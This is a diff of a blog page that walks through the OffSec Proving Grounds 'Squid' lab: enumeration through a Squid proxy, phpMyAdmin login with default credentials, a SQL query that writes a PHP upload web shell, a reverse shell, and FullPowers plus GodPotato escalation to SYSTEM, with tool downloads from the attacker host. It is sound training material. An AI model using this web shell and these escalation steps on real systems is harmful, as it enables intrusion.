@@ -3,30 +3,43 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>OffSec Squid — OffSec PG Writeup · Akshit</title>
-<meta name="description" content="OffSec Squid (OffSec Proving Grounds Play) — full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<title>OffSec Squid - OffSec PG Writeup · Akshit</title>
+<meta name="description" content="OffSec Squid (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
 <meta name="theme-color" content="#030508">
 <meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://akshit0203.github.io/writeups/pg-squid.html">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://akshit0203.github.io/writeups/pg-squid.html">
+<meta property="og:title" content="OffSec Squid - OffSec PG Writeup · Akshit">
+<meta property="og:description" content="OffSec Squid (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta property="og:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="OffSec Squid - OffSec PG Writeup · Akshit">
+<meta name="twitter:description" content="OffSec Squid (OffSec Proving Grounds Play) - full walkthrough by Akshit: enumeration, initial access and privilege escalation.">
+<meta name="twitter:image" content="https://akshit0203.github.io/assets/img/linkedin-banner.jpg">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%236ba3ff'/%3E%3Cpath d='M9 24 16 8l7 16M12 18h8' fill='none' stroke='%23fff' stroke-width='3' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="/assets/img/apple-touch-icon.png">
+<link rel="manifest" href="/site.webmanifest">
 <link rel="preload" href="../assets/fonts/grotesk.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="../assets/css/style.css">
 <link rel="stylesheet" href="../assets/css/writeup.css">
 </head>
 <body class="wu-page">
+<a class="skip-link" href="#main-content">Skip to content</a>
 <div class="bg-orbs" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
 <div class="bg-glow" aria-hidden="true"></div>
 <div class="noise" aria-hidden="true"></div>
 
 <header class="topbar scrolled">
   <div class="wrap">
-    <a class="brand" href="../index.html" aria-label="Akshit — home"><span class="logo">A</span>Akshit</a>
+    <a class="brand" href="../index.html" aria-label="Akshit - home"><span class="logo">A</span>Akshit</a>
     <a class="btn-sm wu-back" href="../index.html#writeups">← all writeups</a>
   </div>
 </header>
 
-<main class="wu-wrap">
+<main class="wu-wrap" id="main-content">
   <header class="wu-head">
-    <p class="eyebrow">OffSec PG · Windows</p>
+    <p class="eyebrow">OffSec PG · Windows · ~8 min read</p>
     <h1>OffSec Squid</h1>
     <div class="wu-meta"><span class="wu-pill">Windows</span><span class="wu-pill diff">Hard</span><span class="wu-date">2026-09-12</span></div>
     <p class="wu-path">Squid proxy port scan <span class="arr">→</span> phpMyAdmin <span class="arr">→</span> SQLi web-shell upload <span class="arr">→</span> FullPowers <span class="arr">→</span> GodPotato (SeImpersonate) <span class="arr">→</span> SYSTEM</p>
@@ -41,7 +54,7 @@
 <li><a href="#1-reconnaissance">1 · Reconnaissance</a></li>
 <li><a href="#2-understanding-the-squid-proxy">2 · Understanding the Squid Proxy</a></li>
 <li><a href="#3-accessing-the-web-application-via-proxy">3 · Accessing the Web Application via Proxy</a></li>
-<li><a href="#4-initial-access-phpmyadmin-to-reverse-shell">4 · Initial Access — phpMyAdmin to Reverse Shell</a></li>
+<li><a href="#4-initial-access-phpmyadmin-to-reverse-shell">4 · Initial Access - phpMyAdmin to Reverse Shell</a></li>
 <li><a href="#5-privilege-escalation">5 · Privilege Escalation</a></li>
 <li><a href="#6-attack-chain-summary">6 · Attack Chain Summary</a></li>
 <li><a href="#7-lessons-learned">7 · Lessons Learned</a></li>
@@ -69,7 +82,7 @@
 </ul>
 <hr />
 <h2 id="1-reconnaissance">1 · Reconnaissance</h2>
-<h3 id="11-full-port-scan">1.1 — Full Port Scan</h3>
+<h3 id="11-full-port-scan">1.1 - Full Port Scan</h3>
 <pre><code class="language-bash">sudo nmap --min-rate 10000 -sCV -p- -Pn 192.168.208.189
 
 </code></pre>
@@ -98,7 +111,7 @@ Host script results:
 Nmap done: 1 IP address (1 host up) scanned in 128.08 seconds
 
 </code></pre>
-<p><strong>Key finding — Squid HTTP Proxy on port 3128:</strong></p>
+<p><strong>Key finding - Squid HTTP Proxy on port 3128:</strong></p>
 <pre><code>3128/tcp  open  http-proxy    Squid http proxy 4.14
 
 </code></pre>
@@ -137,7 +150,7 @@ Kali ──┤ Squid :3128     │
 
 </code></pre>
 <h3 id="enumerating-ports-through-the-proxy">Enumerating Ports Through the Proxy</h3>
-<p>Port 8080 was <strong>not</strong> in our Nmap output — it is only reachable via Squid. We can automate discovery of common web ports:</p>
+<p>Port 8080 was <strong>not</strong> in our Nmap output - it is only reachable via Squid. We can automate discovery of common web ports:</p>
 <pre><code class="language-bash">for port in 80 81 443 8000 8008 8080 8081 8888 8443; do
     echo &quot;===== $port =====&quot;
     curl -x http://192.168.208.189:3128 \
@@ -153,10 +166,10 @@ done
 
 </code></pre>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 2" src="img/pg-squid/02.webp" /></p>
-<p>A website loads — confirming a hidden web server behind the Squid proxy.</p>
+<p>A website loads - confirming a hidden web server behind the Squid proxy.</p>
 <hr />
 <h2 id="3-accessing-the-web-application-via-proxy">3 · Accessing the Web Application via Proxy</h2>
-<h3 id="31-configuring-foxyproxy">3.1 — Configuring FoxyProxy</h3>
+<h3 id="31-configuring-foxyproxy">3.1 - Configuring FoxyProxy</h3>
 <p>Browsing <code>http://192.168.208.189:8080</code> directly does not work; all traffic must flow through the Squid proxy. We configure the <strong>FoxyProxy</strong> browser extension to route traffic through <code>192.168.208.189:3128</code>.</p>
 <p>Install FoxyProxy Standard:</p>
 <pre><code>https://addons.mozilla.org/en-US/firefox/addon/foxyproxy-standard/
@@ -172,13 +185,13 @@ done
 <p>[!WARNING]
 While this proxy is active, <strong>other websites will not load</strong>. Disable the proxy before browsing anything else.</p>
 </blockquote>
-<h3 id="32-discovering-phpmyadmin">3.2 — Discovering phpMyAdmin</h3>
+<h3 id="32-discovering-phpmyadmin">3.2 - Discovering phpMyAdmin</h3>
 <p>The WAMP default page loads and reveals a <strong>phpMyAdmin</strong> link:</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 8" src="img/pg-squid/08.webp" /></p>
 <p><img loading="lazy" decoding="async" alt="546" src="img/pg-squid/09.webp" /></p>
 <hr />
-<h2 id="4-initial-access-phpmyadmin-to-reverse-shell">4 · Initial Access — phpMyAdmin to Reverse Shell</h2>
-<h3 id="41-logging-in-with-default-credentials">4.1 — Logging In with Default Credentials</h3>
+<h2 id="4-initial-access-phpmyadmin-to-reverse-shell">4 · Initial Access - phpMyAdmin to Reverse Shell</h2>
+<h3 id="41-logging-in-with-default-credentials">4.1 - Logging In with Default Credentials</h3>
 <p>Navigate to the phpMyAdmin panel:</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 10" src="img/pg-squid/10.webp" /></p>
 <p>phpMyAdmin default credentials:</p>
@@ -189,11 +202,11 @@ Password: (empty)
 <blockquote>
 <p><em>Some versions use <code>password</code> as the default password.</em></p>
 </blockquote>
-<p>Login succeeds — we now have access to the SQL query console.</p>
+<p>Login succeeds - we now have access to the SQL query console.</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 11" src="img/pg-squid/11.webp" /></p>
-<h3 id="42-writing-a-php-file-upload-shell-via-sql">4.2 — Writing a PHP File-Upload Shell via SQL</h3>
+<h3 id="42-writing-a-php-file-upload-shell-via-sql">4.2 - Writing a PHP File-Upload Shell via SQL</h3>
 <p>The SQL tab allows arbitrary query execution on the server. We use <code>SELECT … INTO OUTFILE</code> to write a PHP upload form directly to the web root.</p>
-<p>Reference: <a href="https://gist.github.com/BababaBlue">BababaBlue Gist — PHP Upload Shell</a></p>
+<p>Reference: <a href="https://gist.github.com/BababaBlue">BababaBlue Gist - PHP Upload Shell</a></p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 12" src="img/pg-squid/12.webp" /></p>
 <pre><code class="language-sql">SELECT 
 &quot;&lt;?php echo '&lt;form action=\&quot;\&quot; method=\&quot;post\&quot; enctype=\&quot;multipart/form-data\&quot; name=\&quot;uploader\&quot; id=\&quot;uploader\&quot;&gt;';echo '&lt;input type=\&quot;file\&quot; name=\&quot;file\&quot; size=\&quot;50\&quot;&gt;&lt;input name=\&quot;_upl\&quot; type=\&quot;submit\&quot; id=\&quot;_upl\&quot; value=\&quot;Upload\&quot;&gt;&lt;/form&gt;'; if( $_POST['_upl'] == \&quot;Upload\&quot; ) { if(@copy($_FILES['file']['tmp_name'], $_FILES['file']['name'])) { echo '&lt;b&gt;Upload Done.&lt;b&gt;&lt;br&gt;&lt;br&gt;'; }else { echo '&lt;b&gt;Upload Failed.&lt;/b&gt;&lt;br&gt;&lt;br&gt;'; }}?&gt;&quot;
@@ -202,7 +215,7 @@ INTO OUTFILE 'C:/wamp/www/uploader.php';
 </code></pre>
 <p>Execute the query:</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 13" src="img/pg-squid/13.webp" /></p>
-<h3 id="43-uploading-the-reverse-shell">4.3 — Uploading the Reverse Shell</h3>
+<h3 id="43-uploading-the-reverse-shell">4.3 - Uploading the Reverse Shell</h3>
 <p>Browse to the newly created upload page:</p>
 <pre><code>http://192.168.208.189:8080/uploader.php
 
@@ -219,7 +232,7 @@ INTO OUTFILE 'C:/wamp/www/uploader.php';
 <p>Upload the reverse shell via the uploader page:</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 17" src="img/pg-squid/17.webp" /></p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 18" src="img/pg-squid/18.webp" /></p>
-<h3 id="44-catching-the-shell">4.4 — Catching the Shell</h3>
+<h3 id="44-catching-the-shell">4.4 - Catching the Shell</h3>
 <p>Start a Netcat listener:</p>
 <pre><code class="language-bash">rlwrap -cAr nc -lvnp 4444
 
@@ -228,7 +241,7 @@ INTO OUTFILE 'C:/wamp/www/uploader.php';
 <pre><code>http://192.168.208.189:8080/exploit.php
 
 </code></pre>
-<p>The browser hangs — and we catch a reverse shell:</p>
+<p>The browser hangs - and we catch a reverse shell:</p>
 <pre><code>└─# rlwrap -cAr nc -lvnp 4444
 listening on [any] 4444 ...
 connect to [192.168.45.206] from (UNKNOWN) [192.168.208.189] 49964
@@ -239,7 +252,7 @@ Microsoft Windows [Version 10.0.17763.2300]
 C:\wamp\www&gt;
 
 </code></pre>
-<h3 id="45-grabbing-localtxt">4.5 — Grabbing <code>local.txt</code></h3>
+<h3 id="45-grabbing-localtxt">4.5 - Grabbing <code>local.txt</code></h3>
 <pre><code>C:\wamp\www&gt;where /r C:\ local.txt
 C:\local.txt
 
@@ -248,11 +261,11 @@ C:\wamp\www&gt;type C:\local.txt
 
 </code></pre>
 <blockquote>
-<p>🚩 <strong>local.txt</strong> — <code>[flag redacted]</code></p>
+<p>🚩 <strong>local.txt</strong> - <code>[flag redacted]</code></p>
 </blockquote>
 <hr />
 <h2 id="5-privilege-escalation">5 · Privilege Escalation</h2>
-<h3 id="51-situational-awareness">5.1 — Situational Awareness</h3>
+<h3 id="51-situational-awareness">5.1 - Situational Awareness</h3>
 <pre><code>C:\wamp\www&gt;whoami
 nt authority\local service
 
@@ -268,13 +281,13 @@ SeCreateGlobalPrivilege       Create global objects          Enabled
 SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
 
 </code></pre>
-<p>We are running as <code>nt authority\local service</code> with <strong>very limited privileges</strong> — notably missing <code>SeImpersonatePrivilege</code> and <code>SeAssignPrimaryTokenPrivilege</code>, which are the typical tokens needed for potato-style escalation.</p>
-<h3 id="52-recovering-privileges-with-fullpowers">5.2 — Recovering Privileges with FullPowers</h3>
+<p>We are running as <code>nt authority\local service</code> with <strong>very limited privileges</strong> - notably missing <code>SeImpersonatePrivilege</code> and <code>SeAssignPrimaryTokenPrivilege</code>, which are the typical tokens needed for potato-style escalation.</p>
+<h3 id="52-recovering-privileges-with-fullpowers">5.2 - Recovering Privileges with FullPowers</h3>
 <p><a href="https://github.com/itm4n/FullPowers">FullPowers</a> creates a scheduled task that spawns a new process with the <strong>default</strong> token for <code>LOCAL SERVICE</code>, restoring stripped privileges.</p>
 <p>Download on Kali:</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 19" src="img/pg-squid/19.webp" /></p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 20" src="img/pg-squid/20.webp" /></p>
-<p>Transfer to the target — start a Python HTTP server on Kali:</p>
+<p>Transfer to the target - start a Python HTTP server on Kali:</p>
 <pre><code class="language-bash">python3 -m http.server 8000
 
 </code></pre>
@@ -319,7 +332,7 @@ SeIncreaseWorkingSetPrivilege Increase a process working set            Enabled
 
 </code></pre>
 <p>We now have <strong>7 privileges</strong> including the critical <code>SeImpersonatePrivilege</code>.</p>
-<h3 id="53-system-shell-via-godpotato">5.3 — SYSTEM Shell via GodPotato</h3>
+<h3 id="53-system-shell-via-godpotato">5.3 - SYSTEM Shell via GodPotato</h3>
 <p><a href="https://github.com/BeichenDream/GodPotato">GodPotato</a> abuses <code>SeImpersonatePrivilege</code> to execute commands as <code>SYSTEM</code>.</p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 21" src="img/pg-squid/21.webp" /></p>
 <p><img loading="lazy" decoding="async" alt="pg-squid screenshot 22" src="img/pg-squid/22.webp" /></p>
@@ -331,7 +344,7 @@ SeIncreaseWorkingSetPrivilege Increase a process working set            Enabled
 <pre><code class="language-bash">curl http://192.168.45.206:8000/GodPotato-NET4.exe -o GodPotato-NET4.exe
 
 </code></pre>
-<p>Transfer <code>nc.exe</code> — locate it on Kali first:</p>
+<p>Transfer <code>nc.exe</code> - locate it on Kali first:</p>
 <pre><code class="language-bash">find /usr/share -iname &quot;nc.exe&quot; 2&gt;/dev/null
 cp /usr/share/windows-resources/binaries/nc.exe .
 
@@ -384,7 +397,7 @@ C:\wamp\www&gt;whoami
 nt authority\system
 
 </code></pre>
-<h3 id="54-grabbing-prooftxt">5.4 — Grabbing <code>proof.txt</code></h3>
+<h3 id="54-grabbing-prooftxt">5.4 - Grabbing <code>proof.txt</code></h3>
 <pre><code>C:\wamp\www&gt;where /r C:\ proof.txt
 C:\Users\Administrator\Desktop\proof.txt
 
@@ -393,7 +406,7 @@ C:\Users\Administrator\Desktop&gt;type proof.txt
 
 </code></pre>
 <blockquote>
-<p>🚩 <strong>proof.txt</strong> — <code>[flag redacted]</code></p>
+<p>🚩 <strong>proof.txt</strong> - <code>[flag redacted]</code></p>
 </blockquote>
 <hr />
 <h2 id="6-attack-chain-summary">6 · Attack Chain Summary</h2>
@@ -435,12 +448,12 @@ C:\Users\Administrator\Desktop&gt;type proof.txt
 <td>Shell as <code>LOCAL SERVICE</code></td>
 </tr>
 <tr>
-<td>Priv Esc — Step 1</td>
+<td>Priv Esc - Step 1</td>
 <td><strong>FullPowers</strong> (scheduled task token recovery)</td>
 <td>Gained <code>SeImpersonatePrivilege</code></td>
 </tr>
 <tr>
-<td>Priv Esc — Step 2</td>
+<td>Priv Esc - Step 2</td>
 <td><strong>GodPotato</strong> (DCOM impersonation)</td>
 <td><code>NT AUTHORITY\SYSTEM</code></td>
 </tr>
@@ -453,7 +466,7 @@ C:\Users\Administrator\Desktop&gt;type proof.txt
 <li><strong>Default credentials still work.</strong> phpMyAdmin with <code>root</code> / no password gave us full database access and the ability to write files to disk.</li>
 <li><strong><code>LOCAL SERVICE</code> ≠ useless.</strong> Even with stripped privileges, <code>FullPowers</code> can recover the default token via scheduled task abuse.</li>
 <li><strong><code>SeImpersonatePrivilege</code> is game over.</strong> Once recovered, potato-family tools (GodPotato, PrintSpoofer, etc.) trivially escalate to <code>SYSTEM</code>.</li>
-<li><strong>FoxyProxy configuration.</strong> Remember to disable the proxy when done — it routes <em>all</em> browser traffic through the target, breaking normal web access.</li>
+<li><strong>FoxyProxy configuration.</strong> Remember to disable the proxy when done - it routes <em>all</em> browser traffic through the target, breaking normal web access.</li>
 </ol>
 <hr />
 <h2 id="tools-used">Tools Used</h2>
@@ -498,7 +511,7 @@ C:\Users\Administrator\Desktop&gt;type proof.txt
     </article>
   </div>
 
-  <footer class="wu-foot"><a class="btn" href="../index.html#writeups">← Back to all writeups</a></footer>
+  <footer class="wu-foot"><a class="wu-nav prev" href="ad-chain-crosslink.html"><span>&larr; Previous</span><b>Hacker Blueprint AD Chain: Crosslink</b></a><a class="wu-nav all" href="../index.html#writeups">All writeups</a><a class="wu-nav next" href="pg-craft.html"><span>Next &rarr;</span><b>OffSec Craft</b></a></footer>
 </main>
 </body>
 </html>
